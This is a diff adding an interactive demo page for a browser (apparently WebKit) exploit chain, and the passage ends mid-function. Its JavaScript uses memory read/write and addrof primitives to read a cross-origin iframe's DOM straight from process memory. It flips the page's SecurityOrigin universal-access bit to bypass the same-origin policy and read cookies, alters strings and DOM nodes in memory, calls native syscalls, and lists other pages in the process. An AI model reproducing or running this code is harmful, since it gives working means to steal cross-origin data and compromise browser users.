@@ -1,0 +1,729 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Chain Interactive Demo</title>
+<style>
+  :root { color-scheme: dark; }
+  * { box-sizing: border-box; }
+  body { margin:0; padding:14px 12px 40px; background:#0d1117; color:#e6edf3;
+         font:14px/1.4 -apple-system,BlinkMacSystemFont,"SF Pro Text",monospace; }
+  h1 { font-size:19px; margin:0 0 4px; }
+  h2 { font-size:15px; margin:18px 0 8px; color:#7ee787; border-bottom:1px solid #30363d; padding-bottom:4px; }
+  .sub { color:#8b949e; font-size:12px; margin-bottom:8px; }
+  .card { background:#161b22; border:1px solid #30363d; border-radius:10px; padding:10px; margin-bottom:12px; }
+  label { display:block; font-size:12px; color:#8b949e; margin:6px 0 3px; }
+  input[type=text] { width:100%; padding:9px 10px; border-radius:8px; border:1px solid #30363d;
+                     background:#0d1117; color:#e6edf3; font:14px monospace; }
+  button { appearance:none; border:0; border-radius:8px; padding:10px 12px; margin:6px 6px 0 0;
+           background:#238636; color:#fff; font-weight:600; font-size:14px; }
+  button.alt { background:#1f6feb; }
+  button.gray { background:#30363d; }
+  pre { white-space:pre-wrap; word-break:break-word; background:#010409; border:1px solid #21262d;
+        border-radius:8px; padding:8px; font:12px/1.35 ui-monospace,Menlo,monospace; margin:8px 0 0;
+        max-height:220px; overflow:auto; }
+  #targetWrap { display:none; margin-top:8px; border:1px solid #30363d; border-radius:8px; overflow:hidden; height:170px; background:#fff; }
+  #targetWrap iframe { width:100%; height:100%; border:0; background:#fff; }
+  .ok { color:#7ee787; } .bad { color:#ff7b72; } .warn { color:#d29922; }
+  .tiny { font-size:11px; color:#8b949e; }
+</style>
+</head>
+<body>
+<button style="position:fixed;top:6px;right:8px;z-index:10;background:#da3633;margin:0;padding:6px 10px;font-size:12px" onclick="if(parent.__ncCloseDemo)parent.__ncCloseDemo()">✕ Close</button>
+<h1>Chain Interactive Demo</h1>
+<div class="sub" id="status">checking primitives...</div>
+
+<div class="card">
+  <h2>1. Cross-origin SOP demo (user-entered URL)</h2>
+  <div class="tiny">Loads a URL cross-origin in an iframe. Native peephole reads its DOM text from WebContent memory (read-only). The cookie button temporarily flips this page's SecurityOrigin universalAccess bit (+0x38) so <code>iframe.contentDocument.cookie</code> reaches the target document's own cookie getter; restored synchronously.</div>
+  <label for="url">Cross-origin URL</label>
+  <input id="url" type="text" value="http://192.0.2.20:8213/secret.html" autocapitalize="off" autocomplete="off" spellcheck="false">
+  <button id="btnSop" onclick="doSopDemo()">Load &amp; read DOM + cookie</button>
+  <button class="alt" onclick="doPeekOnly()">Native DOM peek only</button>
+  <div id="targetWrap"><iframe id="target" title="cross-origin target" referrerpolicy="no-referrer"></iframe></div>
+  <pre id="out1">ready.</pre>
+</div>
+
+<div class="card">
+  <h2>2. Memory expo: string mutation / typed-array alias / DOM text patch</h2>
+  <label for="txt">Your text (ASCII)</label>
+  <input id="txt" type="text" value="HELLO-CHAIN-USER" autocapitalize="off" autocomplete="off" spellcheck="false">
+  <button onclick="doStringMut()">Mutate JS string in place</button>
+  <button class="alt" onclick="doTAAlias()">Alias two typed arrays</button>
+  <button class="alt" onclick="doDomPatch()">Patch DOM text node</button>
+  <pre id="out2">ready.</pre>
+</div>
+
+<div class="card">
+  <h2>3. Native-call console (window.sys)</h2>
+  <label for="sysfn">Method (read-only allowlist)</label>
+  <input id="sysfn" type="text" value="geteuid" autocapitalize="off" autocomplete="off" spellcheck="false">
+  <label for="sysarg">Argument (path for stat64/access/probe/readlink)</label>
+  <input id="sysarg" type="text" value="/etc/hosts" autocapitalize="off" autocomplete="off" spellcheck="false">
+  <button onclick="doSysCall()">Call window.sys method</button>
+  <button class="gray" onclick="doSysList()">List methods</button>
+  <pre id="out3">ready.</pre>
+</div>
+
+<div class="card">
+  <h2>4. Page spy (WebProcess m_pageMap)</h2>
+  <div class="tiny">Walks Document -&gt; Frame -&gt; Page -&gt; Chrome -&gt; ChromeClient -&gt; WebPage -&gt; WebProcess+0x88 map and lists pages in this WebContent process.</div>
+  <button onclick="doPageSpy()">List WebPages in process</button>
+  <pre id="out4">ready.</pre>
+</div>
+
+<script>
+"use strict";
+var P = window.parent;
+var F8 = new Float64Array(1), U8 = new BigUint64Array(F8.buffer);
+function f64(x){ U8[0] = BigInt(x); return F8[0]; }
+function bits(x){ F8[0] = x; return U8[0]; }
+function hx(v){ try { return (v == null) ? "null" : "0x" + BigInt(v).toString(16); } catch(e){ return String(v); } }
+function now(){ return new Date().toISOString().slice(11,19); }
+function out(id, s){ var e = document.getElementById(id); e.textContent += "\n[" + now() + "] " + s; e.scrollTop = e.scrollHeight; }
+function outReset(id, s){ var e = document.getElementById(id); e.textContent = "[" + now() + "] " + s; }
+
+function prims(){
+  var W = P;
+  return { R: W.read64Any || W.__rr, W: W.write64Any, A: W.addrof,
+           rr: W.__rr, NCX: W.NCX, pg: W.__pg, sys: W.sys || W.NCSYS,
+           nc: W.__nc, retarget: W.retarget, restorePtr: W.restorePtr,
+           armWin: W.armWin, ARR: W.__ARR };
+}
+function ready(){
+  var p = prims();
+  var ok = typeof p.R === "function" && typeof p.W === "function" &&
+           typeof p.A === "function" && typeof p.NCX === "object";
+  var st = document.getElementById("status");
+  if (ok) {
+    var pg = p.pg || {};
+    st.innerHTML = '<span class="ok">primitives live</span> · read64Any/write64Any/addrof/NCX · gate S=' +
+      hx(pg.S) + ' · sys=' + typeof p.sys;
+  } else {
+    st.innerHTML = '<span class="bad">primitives not available in parent (R=' + typeof p.R +
+      ' W=' + typeof p.W + ' A=' + typeof p.A + ' NCX=' + typeof p.NCX + ')</span>';
+  }
+  return ok;
+}
+function q(a){
+  var p = prims(); if (typeof p.R !== "function") return null;
+  try { var v = p.R(BigInt(a)); return (typeof v === "bigint") ? v : null; } catch(e){ return null; }
+}
+function w(a, v){
+  var p = prims(); if (typeof p.W !== "function") return false;
+  try { return p.W(BigInt(a), BigInt(v)) === true; } catch(e){ return false; }
+}
+function addrOf(o){
+  var p = prims();
+  try { var a = p.A(o); return (typeof a === "bigint") ? a : BigInt(a); } catch(e){ return null; }
+}
+function norm(v){ return (v == null) ? null : (v & 0x00ffffffffffffffn); }
+function plausible(v){ return v != null && (v & 7n) === 0n && v > 0x10000000n && v < 0x8000000000n; }
+function isAddr(v){ return plausible(v); }
+
+/* ---------- WTF StringImpl decoder (D2 live-confirmed) ---------- */
+function decodeStr(impl, maxLen){
+  impl = norm(impl);
+  if (!plausible(impl)) return null;
+  var q0 = q(impl); if (q0 == null) return null;
+  var len = Number((q0 >> 32n) & 0xffffffffn);
+  if (!len || len > (maxLen || 4096)) return null;
+  var data = q(impl + 8n); if (data == null) return null;
+  var flags = q(impl + 0x10n); if (flags == null) return null;
+  var is8 = (flags & 4n) !== 0n;
+  var d = norm(data);
+  if (d == null || d < 0x10000n) return null;
+  var base = d & ~7n, shift = Number(d & 7n);
+  var cache = {}, out = "";
+  function byteAt(off){
+    var pos = BigInt(off) + BigInt(shift);
+    var qa = base + (pos & ~7n);
+    var key = String(qa);
+    if (cache[key] === undefined) { var v = q(qa); cache[key] = (v == null) ? 0n : v; }
+    var sh = Number((pos & 7n) * 8n);
+    return Number((cache[key] >> BigInt(sh)) & 0xffn);
+  }
+  if (is8) {
+    for (var i = 0; i < len; i++) out += String.fromCharCode(byteAt(i));
+  } else {
+    for (var j = 0; j < len; j++) {
+      var lo = byteAt(2*j), hi = byteAt(2*j + 1);
+      out += String.fromCharCode(lo | (hi << 8));
+    }
+  }
+  return out;
+}
+
+/* ---------- DOM anchor + FrameTree + DOM text walk ---------- */
+function findDocOf(obj){
+  var cell = addrOf(obj); if (cell == null) return null;
+  var offs = [0x18n, 0x10n, 0x20n, 0x08n];
+  for (var i = 0; i < offs.length; i++) {
+    var v = norm(q(cell + offs[i]));
+    if (isAddr(v)) {
+      var n = q(v + 0x20n);
+      if (n != null && ((Number(n & 0xffffn) >> 12) === 9)) return v;
+    }
+  }
+  return null;
+}
+function docOfFrame(frame){
+  var d = norm(q(frame + 0xe8n));
+  if (!isAddr(d)) return null;
+  var n = q(d + 0x20n);
+  if (n == null || ((Number(n & 0xffffn) >> 12) !== 9)) return null;
+  return d;
+}
+function frameOfDoc(doc){
+  var cell = norm(q(doc + 0x280n));
+  if (!isAddr(cell)) return null;
+  var f = norm(q(cell + 8n));
+  if (!isAddr(f)) return null;
+  var d2 = docOfFrame(f);
+  return (d2 === doc) ? f : null;
+}
+function frameChildren(frame){
+  var kids = [], seen = {};
+  function add(f){ if (!isAddr(f) || seen[String(f)]) return; seen[String(f)] = 1; kids.push(f); }
+  var first = norm(q(frame + 0x50n));
+  if (isAddr(first)) {
+    var c = first, guard = 0;
+    while (isAddr(c) && guard++ < 32) { add(c); c = norm(q(c + 0x40n)); }
+  } else {
+    var cell = norm(q(frame + 0x58n));
+    if (isAddr(cell)) {
+      var last = norm(q(cell + 8n));
+      var arr = [], cur = last, guard2 = 0;
+      while (isAddr(cur) && guard2++ < 32) {
+        arr.push(cur);
+        var pcell = norm(q(cur + 0x48n));
+        var prev = isAddr(pcell) ? norm(q(pcell + 8n)) : null;
+        cur = prev;
+      }
+      for (var i = arr.length - 1; i >= 0; i--) add(arr[i]);
+    }
+  }
+  return kids;
+}
+function walkFrames(rootFrame, maxFrames){
+  var out = [], stack = [rootFrame], seen = {}, n = 0;
+  while (stack.length && n < (maxFrames || 64)) {
+    var f = stack.pop();
+    if (!isAddr(f) || seen[String(f)]) continue;
+    seen[String(f)] = 1; n++;
+    var d = docOfFrame(f);
+    var url = null;
+    if (d) {
+      var impl = q(d + 0x388n);
+      url = impl ? decodeStr(impl, 2048) : null;
+    }
+    var local = null;
+    try { local = Number(q(f + 0x88n) & 0xffn); } catch(e){}
+    out.push({ frame: f, doc: d, url: url, local: local });
+    var kids = frameChildren(f);
+    for (var i = kids.length - 1; i >= 0; i--) stack.push(kids[i]);
+  }
+  return out;
+}
+function nodeType(n){
+  var v = q(n + 0x20n); if (v == null) return -1;
+  return Number(v & 0xffffn) >> 12;
+}
+function domText(doc){
+  var parts = [], stack = [doc], seen = {}, count = 0, skipped = 0;
+  while (stack.length && count < 700) {
+    var n = stack.pop();
+    if (!isAddr(n) || seen[String(n)]) continue;
+    seen[String(n)] = 1; count++;
+    var t = nodeType(n);
+    if (t < 0) { skipped++; continue; }
+    if (t === 3) {
+      var impl = q(n + 0x60n);
+      var s = impl ? decodeStr(impl, 2048) : null;
+      if (s) parts.push(s);
+      continue;
+    }
+    if (t !== 1 && t !== 9 && t !== 11) continue;
+    var kids = [], guard = 0;
+    var fc = norm(q(n + 0x60n));
+    if (isAddr(fc)) {
+      var c = fc;
+      while (isAddr(c) && guard++ < 200) {
+        var par = norm(q(c + 0x28n));
+        if (par === n) kids.push(c); else break;
+        var nx = norm(q(c + 0x48n));
+        if (!isAddr(nx) || seen[String(nx)]) break;
+        c = nx;
+      }
+    } else {
+      var lc = norm(q(n + 0x68n));
+      if (isAddr(lc)) {
+        var cc = lc, guard2 = 0;
+        while (isAddr(cc) && guard2++ < 200) {
+          var par2 = norm(q(cc + 0x28n));
+          if (par2 === n) kids.push(cc); else break;
+          var pv = norm(q(cc + 0x40n));
+          if (!isAddr(pv) || seen[String(pv)]) break;
+          cc = pv;
+        }
+        kids.reverse();
+      }
+    }
+    for (var i = kids.length - 1; i >= 0; i--) stack.push(kids[i]);
+  }
+  return { text: parts.join(" ").replace(/\s+/g, " ").trim(), nodes: count, skipped: skipped };
+}
+
+/* ---------- target iframe helpers ---------- */
+function getTargetUrl(){
+  var el = document.getElementById("url");
+  var u = (el.value || "").trim();
+  if (!u) u = "http://192.0.2.20:8213/secret.html";
+  if (!/^[a-z][a-z0-9+.-]*:\/\//i.test(u)) u = "https://" + u;
+  return u;
+}
+function loadTarget(u, timeoutMs){
+  return new Promise(function(resolve){
+    var wrap = document.getElementById("targetWrap");
+    wrap.style.display = "block";
+    var old = document.getElementById("target");
+    var f = document.createElement("iframe");
+    f.id = "target"; f.title = "cross-origin target";
+    f.setAttribute("referrerpolicy", "no-referrer");
+    var done = false;
+    function fin(ok){
+      if (done) return; done = true;
+      clearTimeout(to);
+      resolve({ ok: ok, frame: f });
+    }
+    var to = setTimeout(function(){ fin(false); }, timeoutMs || 9000);
+    f.onload = function(){ fin(true); };
+    old.parentNode.replaceChild(f, old);
+    f.src = u;
+  });
+}
+function findTargetFrame(targetUrl){
+  var myDoc = findDocOf(document);
+  if (!myDoc) return { e: "no-my-doc" };
+  var myFrame = frameOfDoc(myDoc);
+  if (!myFrame) return { e: "no-my-frame" };
+  var pageCell = norm(q(myFrame + 0x18n));
+  var page = isAddr(pageCell) ? norm(q(pageCell + 8n)) : null;
+  if (!isAddr(page)) return { e: "no-page" };
+  var mainFrame = norm(q(page + 0xc8n));
+  if (!isAddr(mainFrame)) return { e: "no-main-frame" };
+  var frames = walkFrames(mainFrame, 64);
+  var want = targetUrl.replace(/\/$/, "");
+  var hit = null;
+  for (var i = 0; i < frames.length; i++) {
+    var fr = frames[i];
+    if (fr.doc === myDoc) continue;
+    if (!fr.url) continue;
+    if (fr.url === want || fr.url === targetUrl || fr.url.indexOf(want) === 0 ||
+        (fr.url.indexOf("192.0.2.20:8213") >= 0 && want.indexOf("192.0.2.20:8213") >= 0) ||
+        fr.url.indexOf("SECRET") >= 0) { hit = fr; break; }
+  }
+  return { myDoc: myDoc, myFrame: myFrame, page: page, mainFrame: mainFrame, frames: frames, hit: hit };
+}
+
+function originInfo(doc){
+  var policy = norm(q(doc + 0xe8n));
+  if (!isAddr(policy)) return null;
+  var origin = norm(q(policy + 8n));
+  if (!isAddr(origin)) return null;
+  var proto = decodeStr(q(origin + 8n), 64);
+  var host = decodeStr(q(origin + 0x10n), 256);
+  var portq = q(origin + 0x18n);
+  return { policy: policy, origin: origin, protocol: proto, host: host,
+           port: portq == null ? null : Number(portq & 0xffffn) };
+}
+function setUniversalAccess(origin, on){
+  var a = origin + 0x38n;
+  var old = q(a);
+  if (old == null) return { e: "gate", a: hx(a) };
+  var neu = on ? (old | 1n) : (old & ~1n);
+  if (!w(a, neu)) return { e: "write", a: hx(a), old: hx(old) };
+  var rb = q(a);
+  return { a: a, old: old, neu: neu, rb: rb, ok: rb === neu };
+}
+
+async function doSopDemo(){
+  outReset("out1", "loading target...");
+  if (!ready()) { out("out1", "primitives missing"); return; }
+  var u = getTargetUrl();
+  out("out1", "URL: " + u);
+  var r = await loadTarget(u, 9000);
+  out("out1", "iframe load: " + (r.ok ? "ok" : "timeout") + " · crossOrigin=" + location.origin + " vs " + u);
+  var ifr = r.frame;
+  var cd0 = null, sopErr = null;
+  try { cd0 = ifr.contentDocument; } catch(e){ sopErr = String(e); }
+  out("out1", "JS SOP before patch: contentDocument=" + String(cd0) + (sopErr ? " err=" + sopErr : ""));
+  try { out("out1", "target JS view of document.cookie: " + (ifr.contentWindow ? "(cross-origin, blocked)" : "no window")); } catch(e){}
+
+  var ft = findTargetFrame(u);
+  if (ft.e) { out("out1", "native frame walk error: " + ft.e); return; }
+  out("out1", "frames in tree: " + ft.frames.length + " · " +
+      ft.frames.map(function(x){ return (x.local === 0 ? "L" : "R" + x.local) + ":" + (x.url || "?"); }).join(" | "));
+  var hit = ft.hit;
+  if (!hit) {
+    out("out1", "no frame URL match; trying last child of demo frame...");
+    for (var i = ft.frames.length - 1; i >= 0; i--) {
+      if (ft.frames[i].doc && ft.frames[i].doc !== ft.myDoc && ft.frames[i].frame !== ft.myFrame) { hit = ft.frames[i]; break; }
+    }
+  }
+  if (hit && hit.doc) {
+    var urlImpl = q(hit.doc + 0x388n);
+    var nurl = urlImpl ? decodeStr(urlImpl, 2048) : null;
+    out("out1", "native peephole frame=" + hx(hit.frame) + " local=" + hit.local +
+        " doc=" + hx(hit.doc) + " url=" + JSON.stringify(nurl));
+    var txt = domText(hit.doc);
+    out("out1", "native DOM text (" + txt.nodes + " nodes, " + txt.skipped + " skipped): " +
+        JSON.stringify(txt.text.slice(0, 500)));
+  } else {
+    out("out1", "native peephole: no child document found");
+  }
+
+  /* Cookie read: temporarily set universalAccess on our own origin(s). */
+  var oi = originInfo(ft.myDoc);
+  var patched = [], restoreFails = 0;
+  if (!oi) { out("out1", "origin patch: could not locate our SecurityOrigin"); return; }
+  out("out1", "our origin: " + oi.protocol + "://" + oi.host + ":" + oi.port +
+      " origin=" + hx(oi.origin));
+  var origins = [oi.origin];
+  try {
+    var go = norm(q(addrOf(window) + 0xf20n));
+    if (isAddr(go) && origins.indexOf(go) < 0) origins.push(go);
+  } catch(e){}
+  try {
+    for (var k = 0; k < origins.length; k++) {
+      var pr = setUniversalAccess(origins[k], true);
+      patched.push({ origin: origins[k], res: pr });
+    }
+    var cd = null, cookie = null, jsText = null, err = null;
+    try {
+      cd = ifr.contentDocument;
+      if (cd) {
+        try { cookie = cd.cookie; } catch(e){ err = "cookie: " + String(e); }
+        try { jsText = cd.body ? (cd.body.innerText || cd.body.textContent) : null; } catch(e){}
+      }
+    } catch(e){ err = String(e); }
+    out("out1", "after universalAccess patch: contentDocument=" + String(cd) +
+        " cookie=" + JSON.stringify(cookie) + (err ? " err=" + err : ""));
+    if (jsText != null) out("out1", "JS DOM text via patched SOP: " + JSON.stringify(String(jsText).replace(/\s+/g," ").slice(0,300)));
+    out("out1", "note: HttpOnly cookies are filtered by document.cookie in WebCore; only the 0x10f7 CookieRequestHeaderFieldValue sync IPC would return them.");
+  } finally {
+    for (var j = patched.length - 1; j >= 0; j--) {
+      var rr = setUniversalAccess(patched[j].origin, false);
+      if (!rr.ok) restoreFails++;
+    }
+    out("out1", "origin restore: " + (restoreFails === 0 ? "ok (universalAccess cleared)" : "FAILED " + restoreFails));
+  }
+}
+
+async function doPeekOnly(){
+  outReset("out1", "read-only native peek...");
+  if (!ready()) return;
+  var u = getTargetUrl();
+  var r = await loadTarget(u, 9000);
+  out("out1", "URL: " + u + " · load=" + (r.ok ? "ok" : "timeout"));
+  var ft = findTargetFrame(u);
+  if (ft.e) { out("out1", "frame walk error: " + ft.e); return; }
+  var hit = ft.hit;
+  if (!hit) { out("out1", "no matching frame in tree"); return; }
+  var nurl = decodeStr(q(hit.doc + 0x388n), 2048);
+  var txt = domText(hit.doc);
+  out("out1", "native url=" + JSON.stringify(nurl) + " local=" + hit.local);
+  out("out1", "native DOM text: " + JSON.stringify(txt.text.slice(0, 600)));
+  out("out1", "no writes performed (pure read-only peephole).");
+}
+
+/* ---------- memory expo ---------- */
+function asciiQword(s8){
+  var v = 0n;
+  for (var i = 0; i < 8; i++) v |= BigInt(s8.charCodeAt(i) & 0xff) << BigInt(8 * i);
+  return v;
+}
+function runtimeAsciiString(raw, len){
+  var s = String(raw || "HELLO").replace(/[^\x20-\x7e]/g, "?");
+  if (!s.length) s = "HELLO";
+  var arr = [];
+  for (var i = 0; i < len; i++) arr.push(s.charAt(i % s.length));
+  return arr.join("");
+}
+function mutateStringImpl(impl, token8){
+  var q0 = q(impl);
+  var len = Number((q0 >> 32n) & 0xffffffffn);
+  var data = norm(q(impl + 8n));
+  var flags = q(impl + 0x10n);
+  var is8 = (flags & 4n) !== 0n;
+  if (!is8) return { e: "not-8bit" };
+  if (len < 8) return { e: "too-short" };
+  if ((data & 7n) !== 0n) return { e: "unaligned", data: hx(data) };
+  var orig = q(data); if (orig == null) return { e: "data-gate" };
+  var neu = asciiQword(token8);
+  var wok = w(data, neu);
+  var rb = q(data);
+  return { data: data, orig: orig, neu: neu, wrote: wok, readback: rb, ok: rb === neu };
+}
+function doStringMut(){
+  outReset("out2", "string mutation...");
+  if (!ready()) return;
+  var raw = document.getElementById("txt").value || "HELLO-CHAIN-USER";
+  var s = runtimeAsciiString(raw, 64);
+  var cell = addrOf(s);
+  var impl = norm(q(cell + 8n));
+  var before = s.slice(0, 12);
+  var r = mutateStringImpl(impl, "PWNED!!!");
+  if (r.e) { out("out2", "gate failed: " + JSON.stringify(r)); return; }
+  var after = s.slice(0, 12);
+  var restored = false;
+  if (w(r.data, r.orig)) { restored = (q(r.data) === r.orig); }
+  out("out2", "cell=" + hx(cell) + " impl=" + hx(impl) + " data=" + hx(r.data));
+  out("out2", "before=" + JSON.stringify(before) + " -> after write64=" + JSON.stringify(after) +
+      " -> restored=" + restored + " final=" + JSON.stringify(s.slice(0, 12)));
+}
+
+function doTAAlias(){
+  outReset("out2", "typed-array alias...");
+  if (!ready()) return;
+  var raw = document.getElementById("txt").value || "ALIASED!";
+  var bytes = [];
+  for (var i = 0; i < raw.length && bytes.length < 8; i++) {
+    var c = raw.charCodeAt(i); if (c >= 32 && c < 127) bytes.push(c);
+  }
+  if (!bytes.length) bytes = [65, 76, 73, 65, 83];
+  var t1 = new Uint8Array(256), t2 = new Uint8Array(256);
+  t1.fill(0x11); t2.fill(0x42);
+  var c1 = addrOf(t1), c2 = addrOf(t2);
+  var v1 = norm(q(c1 + 0x10n)), v2 = norm(q(c2 + 0x10n));
+  var len1 = q(c1 + 0x18n), mode1 = q(c1 + 0x28n);
+  out("out2", "c1=" + hx(c1) + " c2=" + hx(c2) + " v1=" + hx(v1) + " v2=" + hx(v2) +
+      " len1=" + hx(len1) + " mode1=" + hx(mode1));
+  var gate = isAddr(v1) && isAddr(v2) && v1 !== v2 && ((mode1 & 0xffn) === 0x10n) && t1.length === 256 && t2.length === 256;
+  if (!gate) { out("out2", "layout gate failed -- refusing write"); return; }
+  if (!w(c1 + 0x10n, v2)) { out("out2", "write m_vector failed"); return; }
+  var rb = norm(q(c1 + 0x10n));
+  var seen = [];
+  if (rb === v2) {
+    for (var j = 0; j < bytes.length; j++) t1[j] = bytes[j];
+    for (var k = 0; k < bytes.length; k++) seen.push(t2[k]);
+  }
+  var restored = w(c1 + 0x10n, v1) && norm(q(c1 + 0x10n)) === v1;
+  out("out2", "alias readback=" + (rb === v2) + " wrote via t1 -> t2 observed bytes=" + JSON.stringify(seen) +
+      " restored=" + restored + " t1[0]=" + t1[0] + " t2[0]=" + t2[0]);
+}
+
+function doDomPatch(){
+  outReset("out2", "DOM text patch...");
+  if (!ready()) return;
+  var host = document.getElementById("domtarget");
+  if (!host) {
+    host = document.createElement("div");
+    host.id = "domtarget";
+    host.style.cssText = "margin-top:8px;padding:6px;border:1px dashed #30363d;border-radius:6px;color:#d2a8ff;font:12px monospace;";
+    document.getElementById("out2").parentNode.insertBefore(host, document.getElementById("out2"));
+  }
+  var raw = document.getElementById("txt").value || "HELLO-CHAIN-USER";
+  var s = runtimeAsciiString(raw, 64);
+  host.textContent = "";
+  var tn = document.createTextNode(s);
+  host.appendChild(tn);
+  var cell = addrOf(tn);
+  var node = norm(q(cell + 0x18n));
+  if (!isAddr(node)) { out("out2", "text node wrapped pointer not found"); return; }
+  var impl = norm(q(node + 0x60n));
+  if (!isAddr(impl)) { out("out2", "CharacterData m_data impl not found"); return; }
+  var before = host.textContent.slice(0, 12);
+  var r = mutateStringImpl(impl, "DOM-PWN!");
+  if (r.e) { out("out2", "gate failed: " + JSON.stringify(r)); return; }
+  var after = host.textContent.slice(0, 12);
+  var restored = w(r.data, r.orig) && q(r.data) === r.orig;
+  out("out2", "text cell=" + hx(cell) + " node=" + hx(node) + " impl=" + hx(impl));
+  out("out2", "DOM before=" + JSON.stringify(before) + " -> after=" + JSON.stringify(after) +
+      " -> restored=" + restored + " final=" + JSON.stringify(host.textContent.slice(0, 12)));
+}
+
+/* ---------- native-call console ---------- */
+var SYS_SAFE = ["geteuid","getuid","getgid","getegid","stat64","fstat64","getcwd","access","probe","readlink","listdir","opendir"];
+function doSysList(){
+  outReset("out3", "window.sys methods...");
+  var p = prims();
+  if (!p.sys) { out("out3", "window.sys absent"); return; }
+  var keys = [];
+  try { keys = Object.keys(p.sys); } catch(e){}
+  out("out3", "keys (" + keys.length + "): " + keys.join(", "));
+  out("out3", "safe allowlist: " + SYS_SAFE.join(", "));
+}
+function doSysCall(){
+  outReset("out3", "native call...");
+  var p = prims();
+  if (!p.sys) { out("out3", "window.sys absent"); return; }
+  var fn = (document.getElementById("sysfn").value || "").trim();
+  var arg = document.getElementById("sysarg").value || "";
+  if (SYS_SAFE.indexOf(fn) < 0) { out("out3", "refused: method not in read-only allowlist (" + SYS_SAFE.join(",") + ")"); return; }
+  if (typeof p.sys[fn] !== "function") { out("out3", "no such sys method: " + fn); return; }
+  try {
+    var r = (fn === "geteuid" || fn === "getuid" || fn === "getgid" || fn === "getegid" || fn === "getcwd")
+      ? p.sys[fn]() : p.sys[fn](arg);
+    out("out3", "sys." + fn + "(" + JSON.stringify(arg) + ") => " + JSON.stringify(r));
+  } catch(e){ out("out3", "sys." + fn + " threw: " + String(e && e.message || e)); }
+}
+
+/* ---------- page spy (D4) ---------- */
+function forgeRead(T){
+  T = norm(T); if (!isAddr(T)) return { e: "badT" };
+  var H = T - 8n;
+  var orig = q(H);
+  function nanBits(v){ return v != null && (((v >> 52n) & 0x7ffn) === 0x7ffn) && ((v & 0xfffffffffffffn) !== 0n); }
+  if (orig != null && orig !== 0n && !nanBits(orig)) {
+    var HDR = 0x2000000020000000n;
+    if (!w(H, HDR)) return { e: "wH" };
+    var val = q(T);
+    var p = prims();
+    try { if (typeof p.restorePtr === "function") p.restorePtr(); } catch(e){}
+    var ok = w(H, orig);
+    if (!ok) return { e: "restore", H: H, orig: orig };
+    if (val != null) return { v: val, via: "forge" };
+  }
+  var nv = q(T);
+  if (nv != null) return { v: nv, via: "direct" };
+  return { e: "gate" };
+}
+function ptrRead(T){
+  var r = forgeRead(T);
+  if (r.e) return r;
+  var v = norm(r.v);
+  if (!isAddr(v)) return { e: "ptr", raw: hx(r.v) };
+  return { v: v, via: r.via };
+}
+function readRange(T, floor){
+  var minT = norm(T);
+  var H = null, orig = null;
+  for (var d = 8; d <= 0x400; d += 8) {
+    var h = minT - BigInt(d);
+    if (floor != null && h <= norm(floor)) break;
+    var o = q(h);
+    if (o != null && o !== 0n && !(((o >> 52n) & 0x7ffn) === 0x7ffn && (o & 0xfffffffffffffn) !== 0n)) { H = h; orig = o; break; }
+  }
+  if (H == null) return { e: "noH" };
+  var p = prims();
+  if (typeof p.retarget !== "function" || typeof p.restorePtr !== "function" || !p.ARR) return { e: "noWin" };
+  var HDR = 0x2000000020000000n;
+  if (!w(H, HDR)) return { e: "wH" };
+  var val = null, rt = 0;
+  try {
+    rt = p.retarget(H + 8n) ? 1 : 0;
+    if (rt) {
+      var kk = Number((minT - (H + 8n)) / 8n);
+      if (kk >= 0 && kk < 0x20000000) {
+        var x = p.ARR[kk];
+        val = (typeof x === "number") ? bits(x) : (typeof x === "bigint" ? x : null);
+      }
+    }
+  } catch(e){}
+  try { p.restorePtr(); } catch(e){}
+  var ok = w(H, orig);
+  if (!ok) return { e: "restore" };
+  if (val == null) return { e: "win" };
+  return { v: val, H: H, rt: rt };
+}
+function doPageSpy(){
+  outReset("out4", "page spy...");
+  if (!ready()) return;
+  var myDoc = findDocOf(document);
+  if (!myDoc) { out("out4", "no my doc"); return; }
+  var myFrame = frameOfDoc(myDoc);
+  var pageCell = myFrame ? norm(q(myFrame + 0x18n)) : null;
+  var page = isAddr(pageCell) ? norm(q(pageCell + 8n)) : null;
+  out("out4", "myDoc=" + hx(myDoc) + " myFrame=" + hx(myFrame) + " page=" + hx(page));
+  if (!isAddr(page)) return;
+  var chR = ptrRead(page + 0x48n);
+  if (chR.e) { out("out4", "page+0x48 chrome read failed: " + chR.e); return; }
+  var chrome = chR.v;
+  var ccR = ptrRead(chrome + 0x10n);
+  if (ccR.e) { out("out4", "chrome+0x10 cc failed: " + ccR.e); return; }
+  var cc = ccR.v;
+  var implR = ptrRead(cc + 0x10n);
+  if (implR.e) { out("out4", "cc+0x10 wpImpl failed: " + implR.e); return; }
+  var wpImpl = implR.v;
+  var wbR = ptrRead(wpImpl + 8n);
+  if (wbR.e) { out("out4", "wpImpl+8 failed: " + wbR.e); return; }
+  var webPage = wbR.v - 0x10n;
+  var w38 = ptrRead(webPage + 0x38n);
+  out("out4", "chrome=" + hx(chrome) + " cc=" + hx(cc) + " wpImpl=" + hx(wpImpl) +
+      " webPage=" + hx(webPage) + " wp38==page:" + (w38.v === page));
+  var p = prims();
+  var S = BigInt((p.pg && p.pg.S) || 0);
+  var slot = 0x1e49e7610n + S;
+  var wp = norm(q(slot));
+  out("out4", "WebProcess singleton slot=" + hx(slot) + " S=" + hx(S) + " wp=" + hx(wp));
+  if (!isAddr(wp)) {
+    out("out4", "singleton slot gate-blocked; showing self page only");
+    var id0 = q(webPage + 0x30n);
+    var doc0 = ptrRead(q(myFrame + 0xe8n) || myDoc);
+    var u0 = doc0.v ? decodeStr(q(doc0.v + 0x388n), 2048) : null;
+    out("out4", "self pageID=" + hx(id0) + " url=" + JSON.stringify(u0));
+    return;
+  }
+  var tr = readRange(wp + 0x88n, wp + 0x08n);
+  if (tr.e) { out("out4", "wp+0x88 table read failed: " + tr.e); return; }
+  var table = norm(tr.v);
+  var meta = q(table - 8n);
+  if (meta == null) { out("out4", "table-8 metadata gate-null"); return; }
+  var mask = Number(meta & 0xffffffffn), cap = Number((meta >> 32n) & 0xffffffffn);
+  out("out4", "table=" + hx(table) + " meta=" + hx(meta) + " mask=" + mask + " cap=" + cap);
+  if (!cap || cap > 1024 || (cap & (cap - 1)) !== 0) { out("out4", "bad capacity"); return; }
+  var p2 = prims();
+  var H2 = table - 8n, orig2 = meta;
+  var raw = new Float64Array(Math.min(cap * 2, 2048));
+  var rt2 = 0;
+  if (!w(H2, 0x2000000020000000n)) { out("out4", "table window write failed"); return; }
+  try {
+    rt2 = p2.retarget ? (p2.retarget(table) ? 1 : 0) : 0;
